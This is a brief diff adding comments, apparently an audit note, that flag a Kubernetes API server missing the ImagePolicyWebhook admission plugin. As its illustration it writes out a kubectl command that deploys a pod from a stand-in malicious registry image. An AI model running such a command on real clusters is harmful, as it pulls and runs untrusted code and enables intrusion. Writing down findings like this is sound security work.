@@ -1,0 +1,6 @@
+# No image policy webhook configured:
+# kube-apiserver admission plugins list doesn't include ImagePolicyWebhook
+#
+# Anyone can deploy:
+# kubectl run pwned --image=evil-registry.io/malware:latest
+# And it will work!
